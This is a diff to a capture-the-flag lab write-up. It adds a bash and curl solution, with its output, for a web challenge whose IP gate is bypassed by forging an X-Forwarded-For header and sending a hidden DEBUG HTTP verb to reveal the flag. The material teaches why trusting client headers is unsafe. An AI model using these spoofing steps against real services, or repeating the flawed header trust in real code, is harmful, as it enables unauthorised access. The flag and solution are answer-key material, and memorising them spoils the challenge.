@@ -140,7 +140,7 @@ done(find_flag(r.text))
 $ python3 solves/s06_http.py
 [*] GET -> 403
     body: Access restricted to the internal network (10.0.0.0/8).
-    headers: {'Server': 'Werkzeug/3.1.9 Python/3.13.18', 'Date': 'Sat, 12 Dec 2026 03:59:40 GMT', 'Content-Type': 'text/html; charset=utf-8', 'Content-Length': '56', 'Vary': 'X-Forwarded-For', 'Connection': 'close'}
+    headers: {'Server': 'Werkzeug/3.1.9 Python/3.13.18', 'Date': 'Sat, 12 Dec 2026 06:09:28 GMT', 'Content-Type': 'text/html; charset=utf-8', 'Content-Length': '56', 'Vary': 'X-Forwarded-For', 'Connection': 'close'}
 [*] 'Vary: X-Forwarded-For' + message about 10.0.0.0/8 -> the app trusts XFF
 [*] GET with XFF -> 200
     body: Internal client recognised. Nothing to show for this method.
@@ -156,6 +156,42 @@ $ python3 solves/s06_http.py
 **Interpretation:** Two gates. (1) The 403 body names `10.0.0.0/8` and the response carries `Vary: X-Forwarded-For`, so the server makes decisions based on a header *we* send. With `X-Forwarded-For: 10.0.0.5` the gate opens but says "nothing for this method". (2) `OPTIONS` lists `DEBUG`, a non-standard verb. Sending `DEBUG` returns the flag.
 
 **Why it works:** `X-Forwarded-For` is only trustworthy when a proxy you control overwrites it. Here the app reads it directly, so the "client IP" is whatever the client says. The custom verb was "hidden" only from browsers, which never send it.
+
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s06 -->
+_File: `challenges/web/scripts/lab/solves/s06_http.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 06 HTTP gate from a Kali terminal: read the 403 and its headers, spoof X-Forwarded-For, OPTIONS, custom verb.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+U=http://localhost:5000/http/gate
+curl -si $U | grep -E 'HTTP/|Vary|internal'
+curl -si -H 'X-Forwarded-For: 10.0.0.5' $U | head -1
+curl -si -X OPTIONS -H 'X-Forwarded-For: 10.0.0.5' $U | grep -i '^allow'
+curl -s -X DEBUG -H 'X-Forwarded-For: 10.0.0.5' $U | tee /tmp/wk/w06; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w06 | head -1)"
+```
+<!-- END demo-kali s06 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s06 -->
+```text
+$ bash solves/s06_http.sh
+HTTP/1.1 403 FORBIDDEN
+Vary: X-Forwarded-For
+Access restricted to the internal network (10.0.0.0/8).
+HTTP/1.1 200 OK
+Allow: GET, OPTIONS, DEBUG
+debug dump: FLAG{custom_verbs_and_spoofed_headers}
+
+[+] FLAG: FLAG{custom_verbs_and_spoofed_headers}
+```
+<!-- END demo-kali-output s06 -->
 
 ## Troubleshooting and advanced approaches
 
